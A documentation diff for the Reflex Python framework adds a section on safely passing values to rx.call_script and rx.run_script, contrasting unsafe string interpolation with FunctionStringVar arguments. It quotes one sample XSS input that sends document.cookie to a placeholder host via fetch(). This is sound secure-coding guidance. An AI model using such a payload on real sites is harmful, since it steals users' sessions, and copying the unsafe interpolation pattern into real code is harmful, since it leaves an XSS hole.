@@ -40,6 +40,40 @@ section.
 - `_get_hooks` and `_get_custom_code` in an `rx.Component` subclass
 - `Var.create` with `_var_is_local=False`
 
+## Passing Values Safely
+
+`rx.call_script`, `rx.call_function` and `rx.run_script` run their code in the
+user's browser with the full privileges of your page. Never build that code by
+putting user input into the string: a value like `'); fetch("https://evil.example/?c=" + document.cookie);//`
+ends your string literal and runs the rest as code, a cross-site scripting
+(XSS) hole in your app.
+
+This applies to state vars too. In an event trigger, `rx.call_script(f"showMessage('{State.message}')")`
+joins the var's value into the code in the browser, then runs the result.
+
+```python
+# Unsafe: user input becomes part of the code.
+rx.call_script(f"showMessage('{self.message}')")
+rx.call_script(f"showMessage('{State.message}')")
+```
+
+Instead, keep the code fixed and pass values as arguments with
+`rx.vars.FunctionStringVar`. Reflex encodes them as Javascript literals, or as
+references to the var in the browser, so they are always data:
+
+```python
+show_message = rx.vars.FunctionStringVar.create("showMessage")
+
+# In a backend event handler: the value is sent as a quoted string literal.
+rx.run_script(show_message.call(self.message))
+
+# In an event trigger: the call reads the var in the browser.
+rx.button("Show", on_click=rx.run_script(show_message.call(State.message)))
+```
+
+`rx.run_script` takes the same `callback` and `timeout` arguments as
+`rx.call_script`, and can be awaited the same way.
+
 ## Inline Scripts
 
 The `rx.script` component is the recommended way to load inline Javascript for greater control over
